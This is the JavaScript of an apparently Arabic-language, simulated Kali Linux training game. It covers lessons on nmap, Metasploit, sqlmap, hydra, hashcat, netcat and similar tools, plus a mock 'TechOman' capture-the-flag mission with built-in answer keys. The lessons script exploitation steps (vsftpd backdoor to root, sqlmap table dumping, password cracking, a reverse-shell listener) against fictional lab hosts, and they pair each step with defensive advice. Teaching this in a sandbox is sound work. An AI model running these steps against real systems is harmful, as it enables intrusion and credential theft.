+t:[[1,"افحص أشهر المنافذ على الهدف 10.0.0.5",[/^nmap /,/10\.0\.0\.5/],"nmap 10.0.0.5","Starting Nmap 7.94\nNmap scan report for 10.0.0.5\nPORT     STATE SERVICE\n22/tcp   open  ssh\n80/tcp   open  http\n3306/tcp open  mysql","المنفذ 22 للإدارة عن بعد، و80 للويب، و3306 لقاعدة بيانات MySQL ولا يجب أن تكون مكشوفة للجميع."],
+[2,"اكتشف إصدارات الخدمات ونظام التشغيل (-sV و -O أو -A)",[/^nmap /,/10\.0\.0\.5/,/ -a( |$)|( -sv.* -o( |$)| -o .*-sv)/],"nmap -sV -O 10.0.0.5","22/tcp open ssh    OpenSSH 7.2p2\n80/tcp open http   Apache 2.4.18\n3306/tcp open mysql MySQL 5.7.33\nOS: Linux 4.15 - 5.8","معرفة الإصدار تتيح البحث عن ثغراته المعروفة، وإصدارات قديمة = خطر أكبر."],
+[3,"افحص المنفذين 80 و3306 فقط بفحص SYN واحفظ النتيجة في scan.txt",[/^nmap /,/10\.0\.0\.5/,/ -p ?80/,/ -ss/,/ -on scan\.txt/],"nmap -sS -p 80,3306 -oN scan.txt 10.0.0.5","80/tcp open http\n3306/tcp open mysql\n[+] Output saved to scan.txt","حدّد المنافذ لتقليل الضجيج والوقت، واحفظ النتيجة للتقرير."]],
+z:["أي خيار يكشف إصدارات الخدمات؟",["-sV","-oN","-p"],0]},
+{n:"Metasploit",b:"msfconsole",d:"التحقق من الثغرات (بيئة وهمية)",w:"بعد اكتشاف خدمة قديمة، للتحقق من وجود الثغرة فعلياً في المختبر.",f:"msfconsole        start console\nsearch <name>    find modules\nuse <module>     select module\nset RHOSTS <ip>  set target\nrun              execute",
+t:[[1,"شغّل الواجهة msfconsole",[/^msfconsole$/],"msfconsole","=[ metasploit v6.4 ]\n+ -- --=[ 2400 exploits ]\nmsf6 >","الواجهة تجمع آلاف الموديولات: exploits وauxiliary وpayloads."],
+[2,"ابحث عن ثغرة vsftpd",[/^(msf6 > )?search vsftpd$/],"search vsftpd","0  exploit/unix/ftp/vsftpd_234_backdoor  excellent","Rank=excellent تعني أن الموديول مستقر وموثوق."],
+[3,"اختر الموديول exploit/unix/ftp/vsftpd_234_backdoor",[/^use exploit\/unix\/ftp\/vsftpd_234_backdoor$/],"use exploit/unix/ftp/vsftpd_234_backdoor","[*] Using default payload cmd/unix/interact\nmsf6 exploit(vsftpd_234_backdoor) >","الخطوة التالية: تحديد الهدف بـ set RHOSTS ثم التشغيل بـ run."],
+[3,"حدّد الهدف 10.0.0.5 (set RHOSTS)",[/^set rhosts 10\.0\.0\.5$/],"set RHOSTS 10.0.0.5","RHOSTS => 10.0.0.5","تحديد الهدف قبل التشغيل خطوة إلزامية لكل موديول."],
+[3,"نفّذ الاستغلال (run أو exploit)",[/^(run|exploit)$/],"run","[*] 10.0.0.5:21 - Banner: 220 (vsFTPd 2.3.4)\n[*] 10.0.0.5:21 - USER backdoor\n[*] Backdoor service has been spawned\n[+] UID: uid=0(root) gid=0(root)\nmeterpreter >","نجح الاستغلال: صلاحيات root كاملة بسبب باب خلفي مزروع في الإصدار المصاب. الحل: تحديث vsftpd فوراً."]],
+z:["ما الأمر الذي يحدّد الهدف قبل التشغيل؟",["use","set RHOSTS","run"],1]},
+{n:"Wireshark",b:"tshark",d:"تحليل حركة الشبكة (tshark)",w:"لفهم ما يمر في الشبكة وكشف البيانات غير المشفرة.",f:"tshark -r <file.pcap>  read capture\n-Y <filter>   display filter (e.g. http)\n-i <iface>    live capture",
+t:[[1,"اقرأ الملف capture.pcap",[/^tshark /,/-r capture\.pcap/],"tshark -r capture.pcap","1 10.0.0.9 -> 10.0.0.5 TCP [SYN]\n2 10.0.0.5 -> 10.0.0.9 TCP [SYN, ACK]\n3 10.0.0.9 -> 10.0.0.5 HTTP GET /login\n4 10.0.0.9 -> 10.0.0.5 HTTP POST /login","SYN ثم SYN-ACK هي بداية مصافحة TCP الثلاثية."],
+[2,"اعرض حزم HTTP فقط",[/^tshark /,/-r capture\.pcap/,/-y ['"]?http['"]?/],"tshark -r capture.pcap -Y http","3 GET /login HTTP/1.1\n4 POST /login HTTP/1.1","HTTP غير مشفر: أي شخص على الشبكة يقرأ كلمة المرور. استخدم HTTPS."]],
+z:["أي خيار يطبق فلتر عرض؟",["-r","-Y","-i"],1]},
+{n:"Burp Suite",b:"burpsuite",d:"فحص تطبيقات الويب",w:"لاعتراض طلبات المتصفح وتعديلها وفحص ثغرات الويب.",f:"burpsuite       start (proxy 127.0.0.1:8080)\ncurl -x <proxy> <url>  send via proxy",
+t:[[1,"شغّل Burp Suite",[/^burpsuite$/],"burpsuite","Proxy listener on 127.0.0.1:8080\nIntercept is on","الوكيل يقف بين المتصفح والموقع."],
+[2,"أرسل طلباً إلى http://10.0.0.5/login عبر الوكيل 127.0.0.1:8080",[/^curl /,/-x 127\.0\.0\.1:8080/,/http:\/\/10\.0\.0\.5\/login/],"curl -x 127.0.0.1:8080 http://10.0.0.5/login","[Burp] Request intercepted:\nGET /login HTTP/1.1\nHost: 10.0.0.5\n→ Forward / Drop / Send to Repeater","من Repeater يمكنك تعديل الطلب وإعادة إرساله لاختبار المدخلات."]],
+z:["ما منفذ الوكيل الافتراضي؟",["80","8080","443"],1]},
+{n:"Aircrack-ng",b:"aircrack-ng",d:"تدقيق أمان الواي فاي",w:"لاختبار قوة كلمة مرور شبكتك أنت.",f:"airmon-ng start <iface>  monitor mode\naircrack-ng -w <wordlist> <cap>",
+t:[[1,"فعّل وضع المراقبة على wlan0",[/^airmon-ng start wlan0$/],"airmon-ng start wlan0","monitor mode enabled on wlan0mon","وضع المراقبة يسمح بالتقاط الحزم الجوية."],
+[2,"اكسر كلمة المرور من capture.cap بقائمة rockyou.txt",[/^aircrack-ng /,/-w rockyou\.txt/,/capture\.cap/],"aircrack-ng -w rockyou.txt capture.cap","[00:00:03] 1520 keys tested\nKEY FOUND! [ sunshine123 ]","كلمة المرور الشائعة تُكسر بثوانٍ. استخدم عبارة طويلة وWPA3."]],
+z:["ما الذي يحميك من هجمات القوائم؟",["كلمة قصيرة","كلمة طويلة وغير شائعة","إخفاء الشبكة"],1]},
+{n:"John the Ripper",b:"john",d:"تدقيق كلمات المرور",w:"لاختبار قوة كلمات المرور المخزنة كـ hash.",f:"john --wordlist=<file> <hashes>\njohn --show <hashes>",
+t:[[1,"اكسر hashes.txt بقائمة rockyou.txt",[/^john /,/--wordlist=rockyou\.txt/,/hashes\.txt/],"john --wordlist=rockyou.txt hashes.txt","admin123 (admin)\nPassw0rd (sara)","الـ hash لا يخفي كلمة ضعيفة، واستخدم salt وكلمات قوية."],
+[2,"اعرض كلمات المرور المكسورة",[/^john /,/--show/,/hashes\.txt/],"john --show hashes.txt","admin:admin123\nsara:Passw0rd\n2 hashes cracked","يتم حفظ النتائج في ملف john.pot."]],
+z:["ما الأمر الذي يعرض المكسور؟",["--show","--list","-p"],0]},
+{n:"Hydra",b:"hydra",d:"اختبار أمان تسجيل الدخول",w:"لاختبار ضعف كلمات مرور الخدمات وغياب قفل الحساب.",f:"hydra -l <user> -P <wordlist> <ip> <service>\n-l single user  -L user list\n-P pass list    -p single pass",
+t:[[2,"جرّب المستخدم admin بقائمة pass.txt على SSH للهدف 10.0.0.5",[/^hydra /,/-l admin/,/-p pass\.txt/,/10\.0\.0\.5/,/ssh/],"hydra -l admin -P pass.txt 10.0.0.5 ssh","[22][ssh] host: 10.0.0.5 login: admin password: 123456\n1 target completed","الحل: قفل الحساب بعد محاولات فاشلة + مصادقة ثنائية + مفاتيح SSH."]],
+z:["أي خيار يحدد قائمة كلمات المرور؟",["-l","-P","-s"],1]},
+{n:"Nikto",b:"nikto",d:"فحص خوادم الويب",w:"فحص سريع لأخطاء الإعداد والإصدارات القديمة.",f:"nikto -h <host>\n-p port  -o output",
+t:[[1,"افحص خادم الويب 10.0.0.5",[/^nikto /,/-h (http:\/\/)?10\.0\.0\.5/],"nikto -h 10.0.0.5","+ Server: Apache/2.4.18\n+ X-Frame-Options header missing\n+ /admin/: Directory found","غياب ترويسات الحماية وإصدار Apache القديم يستحقان المعالجة."]],
+z:["ما الخيار الذي يحدد المضيف؟",["-h","-u","-t"],0]},
+{n:"Gobuster",b:"gobuster",d:"اكتشاف المجلدات",w:"لإيجاد صفحات ومجلدات مخفية على موقع.",f:"gobuster dir -u <url> -w <wordlist>\n-x php,txt  extensions",
+t:[[1,"اكتشف المجلدات على http://10.0.0.5 بالقائمة common.txt",[/^gobuster dir /,/-u http:\/\/10\.0\.0\.5/,/-w common\.txt/],"gobuster dir -u http://10.0.0.5 -w common.txt","/admin  (301)\n/backup (403)\n/login  (200)","403 تعني موجود لكن ممنوع، و301 إعادة توجيه لمجلد."]],
+z:["ماذا تعني الحالة 403؟",["غير موجود","موجود لكن ممنوع","نجاح"],1]},
+{n:"SQLmap",b:"sqlmap",d:"اختبار حقن SQL",w:"للتحقق من أن مدخلات التطبيق لا تسمح بحقن SQL.",f:"sqlmap -u <url> --dbs\n-D <db> --tables\n-D <db> -T <table> --dump",
+t:[[2,"اختبر الرابط http://10.0.0.5/item.php?id=1 وسرد قواعد البيانات",[/^sqlmap /,/-u ['"]?http:\/\/10\.0\.0\.5\/item\.php\?id=1/,/--dbs/],'sqlmap -u "http://10.0.0.5/item.php?id=1" --dbs',"[INFO] parameter 'id' is vulnerable\n[*] information_schema\n[*] shop\n[*] mysql","وجود الثغرة يعني أن المدخل يصل لقاعدة البيانات دون تعقيم."],
+[3,"اسرد جداول قاعدة shop",[/^sqlmap /,/-u ['"]?http:\/\/10\.0\.0\.5\/item\.php\?id=1/,/-d shop/,/--tables/],'sqlmap -u "http://10.0.0.5/item.php?id=1" -D shop --tables',"Database: shop\n| users |\n| items |","الحل: Prepared Statements والتحقق من المدخلات."]],
+z:["أفضل حماية من حقن SQL؟",["إخفاء الصفحة","Prepared Statements","تغيير المنفذ"],1]},
+{n:"WPScan",b:"wpscan",d:"فحص ثغرات مواقع ووردبريس",w:"عند اكتشاف أن الموقع يعمل بوردبريس، تستخدم wpscan لفحص الإضافات والقوالب الضعيفة.",f:"wpscan --url <url>\n--enumerate vp   vulnerable plugins\n--enumerate u    users\n--api-token <k>  vulnerability DB",
+t:[[1,"افحص موقع ووردبريس على http://10.0.0.5",[/^wpscan /,/--url http:\/\/10\.0\.0\.5/],"wpscan --url http://10.0.0.5","[+] WordPress version 5.4 identified\n[+] Theme: twentytwenty\n[+] 2 vulnerable plugins found","الإصدار القديم يعني ثغرات معروفة وموثقة علناً."],
+[2,"عدّد الإضافات الضعيفة والمستخدمين (--enumerate vp,u)",[/^wpscan /,/--url http:\/\/10\.0\.0\.5/,/--enumerate/,/vp.*u|u.*vp/],"wpscan --url http://10.0.0.5 --enumerate vp,u","[+] contact-form-7 v5.1 - SQLi (CVE-2020-XXXX)\n[+] user found: admin","معرفة اسم المستخدم admin يسهّل هجمات كلمات المرور لاحقاً."]],
+z:["ماذا يفحص الخيار --enumerate u؟",["الإضافات","المستخدمين","القوالب"],1]},
+{n:"Hashcat",b:"hashcat",d:"كسر كلمات المرور بسرعة GPU",w:"أسرع بكثير من John عند وجود كرت رسومية (GPU) وكميات كبيرة من التجزئات.",f:"hashcat -m <mode> -a <attack> <hashfile> <wordlist>\n-m 0     MD5\n-m 1000  NTLM\n-a 0     wordlist attack",
+t:[[2,"اكسر hash من نوع MD5 داخل hash.txt بقائمة rockyou.txt",[/^hashcat /,/-m ?0\b/,/-a ?0\b/,/hash\.txt/,/rockyou\.txt/],"hashcat -m 0 -a 0 hash.txt rockyou.txt","5f4dcc3b5aa765d61d8327deb882cf99:password\nSession completed","الخيار -m يحدد نوع التجزئة بدقة واختيار خاطئ له يعني فشل الكسر."]],
+z:["ماذا يحدّد الخيار -m في hashcat؟",["نوع الهجوم","نوع التجزئة (hash)","القائمة"],1]},
+{n:"Netcat",b:"nc",d:"أداة شبكية متعددة الاستخدامات",w:"لإنشاء اتصالات شبكية يدوية أو استقبال اتصال shell بعد استغلال ثغرة.",f:"nc -lvnp <port>   listen for connection\nnc <ip> <port>    connect to host\n-e  execute shell (للاختبار فقط)",
+t:[[1,"افتح مستمعاً على المنفذ 4444 لانتظار اتصال عكسي",[/^nc /,/-l/,/4444/],"nc -lvnp 4444","listening on [any] 4444 ...","الاستماع على منفذ هو أساس كثير من اتصالات ما بعد الاختراق (reverse shell)."]],
+z:["ما وظيفة الخيار -l في nc؟",["الاتصال بخادم","الاستماع لاتصال وارد","حذف ملف"],1]},
+{n:"Maltego",b:"maltego",d:"استخبارات OSINT ورسم العلاقات",w:"قبل أي فحص تقني، يستخدم Maltego لجمع معلومات عامة عن الشركة (نطاقات، بريد، أسماء) ورسم العلاقات بينها.",f:"أداة رسومية (GUI):\n1) أضف Entity (Domain/Person/Email)\n2) شغّل Transform لجلب بيانات مرتبطة\n3) اربط النتائج في رسم بياني (graph)",
+t:[[1,"أضف نطاق Domain techoman.com وشغّل transform whois عليه",[/techoman\.com/,/whois/],"maltego transform whois techoman.com","[+] Registrar: Oman-NIC\n[+] Admin email: admin@techoman.com\n[+] Related domain: techoman-support.com","اكتشاف نطاق فرعي جديد يوسّع نطاق الفحص التقني اللاحق."]],
+z:["ما الهدف الرئيسي من Maltego؟",["كسر كلمات المرور","جمع ورسم معلومات OSINT","فحص المنافذ"],1]},
+{n:"Searchsploit",b:"searchsploit",d:"البحث عن ثغرات وExploits جاهزة",w:"بعد معرفة اسم وإصدار الخدمة، يستخدم searchsploit للبحث في قاعدة Exploit-DB محلياً دون إنترنت.",f:"searchsploit <keyword>\n-m <id>  نسخ exploit للمجلد الحالي\n-x <id>  عرض الكود",
+t:[[1,"ابحث عن ثغرات vsftpd 2.3.4",[/^searchsploit /,/vsftpd/],"searchsploit vsftpd 2.3.4","Exploits: Title\nvsftpd 2.3.4 - Backdoor Command Execution","وجود exploit جاهز يسرّع التحقق من الثغرة دون كتابة كود جديد."],
+[2,"انسخ exploit رقم 49757 إلى المجلد الحالي",[/^searchsploit /,/-m/,/49757/],"searchsploit -m 49757","Exploit: 49757.py copied to /home/kali/","يمكن تعديل الكود المنسوخ ليلائم بيئة الاختبار."]],
+z:["ما ميزة searchsploit الأساسية؟",["يفحص المنافذ","يبحث محلياً عن Exploits جاهزة","يكسر كلمات المرور"],1]},
+{n:"Tcpdump",b:"tcpdump",d:"التقاط وتحليل حركة الشبكة من سطر الأوامر",w:"بديل سطر أوامر لـ Wireshark، مفيد على الخوادم بدون واجهة رسومية.",f:"tcpdump -i <iface>   التقاط مباشر\n-w file.pcap         حفظ في ملف\n-r file.pcap         قراءة ملف\n'port 80'            فلترة",
+t:[[1,"التقط حركة المنفذ 80 على الواجهة eth0 واحفظها في web.pcap",[/^tcpdump /,/-i eth0/,/-w web\.pcap/,/port 80/],"tcpdump -i eth0 -w web.pcap port 80","tcpdump: listening on eth0\n12 packets captured\nsaved to web.pcap","تحديد port 80 فقط يقلّل حجم الالتقاط ويركز على حركة الويب."]],
+z:["ما الخيار الذي يحفظ الالتقاط في ملف؟",["-r","-w","-i"],1]},
+{n:"Enum4linux",b:"enum4linux",d:"تعداد مشاركات وخدمات Samba/Windows",w:"بعد اكتشاف منفذ 445/139 مفتوح، يستخدم enum4linux لجمع معلومات المستخدمين والمشاركات.",f:"enum4linux -a <ip>   تعداد شامل\n-U  المستخدمون\n-S  المشاركات",
+t:[[2,"نفّذ تعداداً شاملاً على خادم الملفات 10.0.0.8",[/^enum4linux /,/-a/,/10\.0\.0\.8/],"enum4linux -a 10.0.0.8","[+] Users: admin, backup_svc\n[+] Shares: \\\\10.0.0.8\\backup (Everyone: Full Access)","مشاركة backup مفتوحة للجميع — نقطة ضعف خطيرة لتسريب البيانات."]],
+z:["ماذا يكتشف enum4linux عادة؟",["ثغرات SQL","مستخدمين ومشاركات Windows/Samba","كلمات مرور واي فاي"],1]},
+{n:"Ffuf",b:"ffuf",d:"Fuzzing سريع لاكتشاف المسارات والمعاملات",w:"أسرع بديل لـ Gobuster، ويدعم تخمين قيم المعاملات (parameters) أيضاً.",f:"ffuf -u <url>/FUZZ -w <wordlist>\n-u \"url?param=FUZZ\"  fuzz parameter\n-mc 200              match status code",
+t:[[2,"اكتشف المسارات على http://10.0.0.5/FUZZ بقائمة common.txt مع إظهار الحالة 200 فقط",[/^ffuf /,/-u http:\/\/10\.0\.0\.5\/fuzz/,/-w common\.txt/,/-mc 200/],"ffuf -u http://10.0.0.5/FUZZ -w common.txt -mc 200","login     [Status: 200]\nitem.php  [Status: 200]\n:: Progress: [50/50]","-mc 200 يصفّي النتائج ليعرض فقط الصفحات الموجودة فعلاً."]],
+z:["ما الكلمة المحجوزة التي يستبدلها ffuf بالقائمة؟",["FUZZ","WORD","TARGET"],0]}
+];
+const $=i=>document.getElementById(i);
+let S={d:{},s:{},h:{},z:{},p:0};
+try{Object.assign(S,JSON.parse(localStorage.getItem("kali2")||"{}"))}catch(e){}
+let ti=0,ki=0;
+const k=(a,b)=>a+"-"+b,sv=()=>{try{localStorage.setItem("kali2",JSON.stringify(S))}catch(e){}};
+const full=i=>T[i].t.every((_,j)=>S.d[k(i,j)]);
+function out(s,c){const d=document.createElement("div");if(c)d.className=c;d.textContent=s;$("term").appendChild(d);$("term").scrollTop=1e9}
+function stats(){const tot=T.reduce((a,t)=>a+t.t.length,0),n=Object.keys(S.d).length;$("pb").style.width=n/tot*100+"%";
+const lvl=S.p<40?"مبتدئ":S.p<120?"متوسط":"محترف";
+$("st").textContent="⭐ "+S.p+" نقطة | المستوى: "+lvl+" | المهام: "+n+"/"+tot+" "+T.map((t,i)=>full(i)?"🏅"+t.n:"").join(" ");
+$("cb2").style.display=n==tot?"inline-block":"none"}
+function nav(){$("nav").innerHTML="";T.forEach((t,i)=>{const b=document.createElement("button");b.textContent=t.n+(full(i)?" ✓":"");b.className=i==ti?"on":"";b.onclick=()=>{ti=i;ki=Math.max(0,T[i].t.findIndex((_,j)=>!S.d[k(i,j)]&&!S.s[k(i,j)]));if(ki<0)ki=0;load()};$("nav").appendChild(b)})}
+function task(){const t=T[ti].t[ki];$("tk").innerHTML="<b>["+LV[t[0]-1]+"] المهمة "+(ki+1)+"/"+T[ti].t.length+":</b> "+t[1]+(S.d[k(ti,ki)]?" ✅":"")}
+function quiz(){const q=T[ti].z,z=$("qz");z.innerHTML="";if(!full(ti)){z.innerHTML='<p class="d">🔒 أنهِ جميع مهام الأداة لفتح الاختبار القصير.</p>';return}
+if(S.z[ti]!==undefined){z.innerHTML='<p class="d">📝 الاختبار القصير: تم ('+(S.z[ti]?"إجابة صحيحة +5":"إجابة خاطئة")+")</p>";return}
+z.innerHTML="<b>📝 اختبار قصير: "+q[0]+"</b>";q[1].forEach((o,i)=>{const b=document.createElement("button");b.className="o";b.textContent=o;b.onclick=()=>{S.z[ti]=i==q[2]?1:0;if(i==q[2])S.p+=5;sv();stats();quiz()};z.appendChild(b)})}
+function load(){const t=T[ti];$("tn").textContent=t.n;$("td").textContent=t.d;
+$("ls").innerHTML="<p>"+t.w+"</p><pre class='f'></pre>";$("ls").querySelector("pre").textContent=t.f;
+$("term").innerHTML="";task();nav();stats();quiz();out("kali@lab:~$ مرحباً! اكتب help للمساعدة.","pr")}
+function sys(c){
+if(c=="ls"){out("capture.pcap  capture.cap  hashes.txt  rockyou.txt  common.txt  pass.txt");return 1}
+if(c=="pwd"){out("/home/kali");return 1}if(c=="whoami"){out("kali");return 1}
+if(/^cd( |$)/.test(c)){return 1}
+if(c=="cat hashes.txt"){out("admin:21232f297a57a5a743894a0e4a801fc3\nsara:0d107d09f5bbe40cade3de5c71e9e9b7");return 1}
+if(/^cat /.test(c)){out("cat: "+c.slice(4)+": No such file or directory","er");return 1}
+let m=c.match(/^ping( -c \d+)? (\S+)$/);if(m){out(m[2]=="10.0.0.5"?"64 bytes from 10.0.0.5: icmp_seq=1 ttl=64 time=0.9 ms\n--- 0% packet loss ---":"From 10.0.0.9 icmp_seq=1 Destination Host Unreachable","")==0;return 1}
+for(const t of T){if(c=="man "+t.b||(c.startsWith(t.b+" ")&&/ (-h|--help)$/.test(c))){out(t.f,"in");return 1}}
+return 0}
+function run(){const raw=$("cmd").value.trim();if(!raw)return;$("cmd").value="";recordHistory("cmd",raw);out("kali@lab:~$ "+raw,"pr");
+const c=raw.toLowerCase().replace(/\s+/g," "),tk=T[ti].t[ki],K=k(ti,ki);
+if(c=="clear"){$("term").innerHTML="";return}
+if(c=="help"){out("hint | solution | next | clear | ls | cat | ping | man <tool> | <tool> --help","in");return}
+if(c=="hint")return hint();if(c=="solution")return sol();if(c=="next")return nxt();
+if(sys(c))return;
+if(tk[2].every(r=>r.test(c))){out(tk[4]);out("📘 "+tk[5],"nt");
+if(!S.d[K]){const g=Math.max(1,10*tk[0]-3*(S.h[K]||0));S.p+=g;S.d[K]=1;sv();out("✅ أحسنت! +"+g+" نقطة","pr")}else out("✅ أنجزتها سابقاً","pr");task();nav();stats();quiz();return}
+const w=c.split(" ")[0],tl=T.findIndex(t=>t.b==w||(w=="airmon-ng"&&t.b=="aircrack-ng")||(ti==1&&/^(search|use|set|run)$/.test(w)));
+if(tl<0)out("bash: "+w+": command not found","er");
+else if(tl!=ti)out("[محاكاة] الأداة تعمل، لكن المهمة الحالية في درس "+T[ti].n+".","er");
+else out("[محاكاة] الأمر لا يحقق هدف المهمة. جرّب "+T[ti].b+" --help أو اكتب hint.","er")}
+function hint(){const K=k(ti,ki),s=T[ti].t[ki][3].split(" ");S.h[K]=(S.h[K]||0)+1;sv();out("💡 الأداة: "+s[0]+" — عدد كلمات الأمر: "+s.length+(s.length>2?" — يحتوي: "+s[1]:"")+" (-3 نقاط)","in")}
+function sol(){S.s[k(ti,ki)]=1;sv();out("👁 الحل: "+T[ti].t[ki][3]+" (لا نقاط لهذه المهمة)","in")}
+function nxt(){const K=k(ti,ki);if(!S.d[K]&&!S.s[K]){out("🔒 أنجز المهمة أولاً أو اعرض الحل لتتخطاها.","er");return}
+if(ki<T[ti].t.length-1)ki++;else{ti=(ti+1)%T.length;ki=0}load()}
+$("cmd").addEventListener("keydown",e=>{if(e.key=="Enter")run()});
+$("go").onclick=run;$("hb").onclick=hint;$("sb").onclick=sol;$("nb").onclick=nxt;$("cl").onclick=()=>{$("term").innerHTML=""};
+$("cb2").onclick=()=>{$("cert").style.display="block";$("cp").textContent="النقاط: "+S.p+" — التاريخ: "+new Date().toLocaleDateString("ar");$("cert").scrollIntoView()};
+load();
+
+// ===== Mission: TechOman =====
+const MH={"10.0.0.5":{n:"TechOman-Web",p:{22:["ssh","OpenSSH 7.2p2 Ubuntu"],80:["http","Apache httpd 2.4.18"],3306:["mysql","MySQL 5.7.33"]}},"10.0.0.8":{n:"TechOman-Files",p:{139:["netbios-ssn","Samba 4.3.11"],445:["microsoft-ds","Samba 4.3.11"]}},"10.0.0.12":{n:"TechOman-Cam",p:{80:["http","GoAhead-Webs"],554:["rtsp","IP Camera httpd"]}}};
+const FLAG="🚩 TECHOMAN{sql_injection_leads_to_root}";
+const MS=[
+{id:"sweep",ti:"اكتشف الأجهزة الحية على شبكة 10.0.0.0/24 (ping sweep)",so:"nmap -sn 10.0.0.0/24",test:c=>/^nmap /.test(c)&&/-sn/.test(c)&&/10\.0\.0\.0\/24/.test(c),out:()=>"Nmap scan report\nHost 10.0.0.5 (TechOman-Web) is up\nHost 10.0.0.8 (TechOman-Files) is up\nHost 10.0.0.12 (TechOman-Cam) is up\n3 hosts up",note:"ثلاثة أهداف مكتشفة. ابدأ بخادم الويب فهو الأكثر عرضة للخطر."},
+{id:"port",ti:"افحص منافذ وإصدارات خدمات 10.0.0.5 (استخدم -sV)",so:"nmap -sV 10.0.0.5",test:c=>/^nmap /.test(c)&&/10\.0\.0\.5/.test(c)&&/-sv/.test(c),out:()=>{const h=MH["10.0.0.5"];return "Nmap scan report for 10.0.0.5\n"+Object.entries(h.p).map(([p,v])=>p+"/tcp open  "+v[0]+"  "+v[1]).join("\n")},note:"المنفذ 80 هو نقطة الدخول لتطبيق الويب."},
+{id:"web",ti:"اكتشف مجلدات الموقع http://10.0.0.5 بقائمة common.txt (gobuster)",so:"gobuster dir -u http://10.0.0.5 -w common.txt",test:c=>/^gobuster dir /.test(c)&&/-u http:\/\/10\.0\.0\.5/.test(c)&&/-w common\.txt/.test(c),out:()=>"/admin    (Status: 301)\n/backup   (Status: 403)\n/login    (Status: 200)\n/item.php (Status: 200)",note:"/backup ممنوع (403) لكن موجود — نسخ احتياطية قد تكون مكشوفة لاحقاً. التطبيق في item.php."},
+{id:"dbs",ti:"استخدم sqlmap على http://10.0.0.5/item.php?id=1 لسرد قواعد البيانات (--dbs)",so:'sqlmap -u "http://10.0.0.5/item.php?id=1" --dbs',test:c=>/^sqlmap /.test(c)&&/item\.php\?id=1/.test(c)&&/--dbs/.test(c),out:()=>"[INFO] parameter 'id' is vulnerable\navailable databases [2]:\n[*] information_schema\n[*] shop",note:"المعامل id غير معقّم — ثغرة حقن SQL مؤكدة."},
+{id:"tab",ti:"اسرد جداول قاعدة shop (-D shop --tables)",so:'sqlmap -u "http://10.0.0.5/item.php?id=1" -D shop --tables',test:c=>/^sqlmap /.test(c)&&/-d shop/.test(c)&&/--tables/.test(c),out:()=>"Database: shop\n[2 tables]\n| users  |\n| orders |",note:"جدول users هو الهدف التالي."},
+{id:"dump",ti:"استخرج بيانات جدول users (-D shop -T users --dump)",so:'sqlmap -u "http://10.0.0.5/item.php?id=1" -D shop -T users --dump',test:c=>/^sqlmap /.test(c)&&/-d shop/.test(c)&&/-t users/.test(c)&&/--dump/.test(c),out:()=>"Database: shop  Table: users\n| id | user  | password_hash                    |\n| 1  | admin | 5f4dcc3b5aa765d61d8327deb882cf99 |\n[+] saved to users_dump.txt",note:"الـ hash وحده لا يحمي كلمة مرور شائعة — سنجربه بقائمة كلمات."},
+{id:"john",ti:"اكسر users_dump.txt بقائمة rockyou.txt (john)",so:"john --wordlist=rockyou.txt users_dump.txt",test:c=>/^john /.test(c)&&/--wordlist=rockyou\.txt/.test(c)&&/users_dump\.txt/.test(c),out:()=>"Loaded 1 password hash\npassword         (admin)\n1g 0:00:00:02 DONE",note:"كلمة المرور 'password' — من أضعف الكلمات الممكنة."},
+{id:"login",ti:"سجّل الدخول عبر SSH: ssh admin@10.0.0.5",so:"ssh admin@10.0.0.5",test:c=>/^ssh /.test(c)&&/admin@10\.0\.0\.5/.test(c),out:()=>"admin@10.0.0.5's password:",note:""},
+{id:"flag",ti:"بعد الدخول: اعرض الملفات (ls) ثم اقرأ العلم (cat flag.txt)",so:"ls ثم cat flag.txt",test:()=>false,out:()=>"",note:""}];
+let ms={s:0,h:0,w:0,aw:false,li:false,don:false};
+try{Object.assign(ms,JSON.parse(localStorage.getItem("kaliMission")||"{}"))}catch(e){}
+const msv=()=>{try{localStorage.setItem("kaliMission",JSON.stringify(ms))}catch(e){}};
+function mOut(s,c){const d=document.createElement("div");if(c)d.className=c;d.textContent=s;$("mterm").appendChild(d);$("mterm").scrollTop=1e9}
+function mNav(){$("mnav").innerHTML="";MS.forEach((s,i)=>{const b=document.createElement("button");b.textContent=(i<ms.s?"✅ ":i==ms.s?"➡ ":"🔒 ")+(i+1)+". "+s.id;b.className=i==ms.s?"now":i<ms.s?"done":"";$("mnav").appendChild(b)})}
+function mLoad(){mNav();if(ms.don){$("mtk").innerHTML="<b>✅ اكتملت المهمة!</b>";$("mrep").style.display="block";$("mrep").innerHTML="<b>النتيجة: "+Math.max(0,100-5*ms.h-5*ms.w+(ms.bonus||0))+"/100</b><br>تلميحات: "+ms.h+" — محاولات خاطئة: "+ms.w+" — نقاط إضافية: "+(ms.bonus||0)+"<br><b>ATT&CK:</b> T1595 استطلاع ← T1190 استغلال تطبيق عام ← T1110 تخمين كلمة مرور ← T1078 حساب صالح";renderQuiz("mqz","mq",MQ,ms,msv);return}
+const s=MS[ms.s];$("tk");$("mtk").innerHTML="<b>المرحلة "+(ms.s+1)+"/"+MS.length+":</b> "+s.ti+(ms.li&&s.id=="flag"?" <br><small>مسجّل دخولك الآن كـ admin@TechOman-Web</small>":"")+(ms.bonus?" <br><small>⭐ نقاط إضافية: "+ms.bonus+"</small>":"")}
+function mRun(){const raw=$("mcmd").value.trim();if(!raw)return;$("mcmd").value="";recordHistory("mcmd",raw);mOut(ms.li?"admin@webserver:~$ "+raw:"kali@lab:~$ "+raw,"pr");
+if(ms.don)return;
+const c=raw.toLowerCase().replace(/\s+/g," ");
+if(c=="clear"){$("mterm").innerHTML="";return}
+if(c=="hint"){ms.h++;msv();mOut("💡 "+MS[ms.s].so,"in");return}
+if(ms.aw){if(raw=="password"){ms.aw=false;ms.li=true;ms.s++;msv();mOut("Welcome, admin@TechOman-Web ✅","pr");mLoad()}else{ms.w++;msv();mOut("Permission denied, please try again.","er")}return}
+let gt=null,c2=c;const gm=c.match(/^(.*?)\s*\|\s*grep\s+(\S+)$/);if(gm){c2=gm[1];gt=gm[2]}
+function gf(t){return gt?(t.split("\n").filter(l=>l.toLowerCase().includes(gt)).join("\n")||"(no match)"):t}
+if(/^nikto /.test(c2)&&/-h (http:\/\/)?10\.0\.0\.5/.test(c2)){if(!ms.nk){ms.nk=true;ms.bonus=(ms.bonus||0)+10;msv()}mOut(gf("+ Server: Apache/2.4.18\n+ X-Frame-Options header is not present\n+ Apache/2.4.18 appears outdated\n+ /admin/: Directory found"));mOut("📘 نقاط إضافية: +10 (أول استخدام فقط)","nt");return}
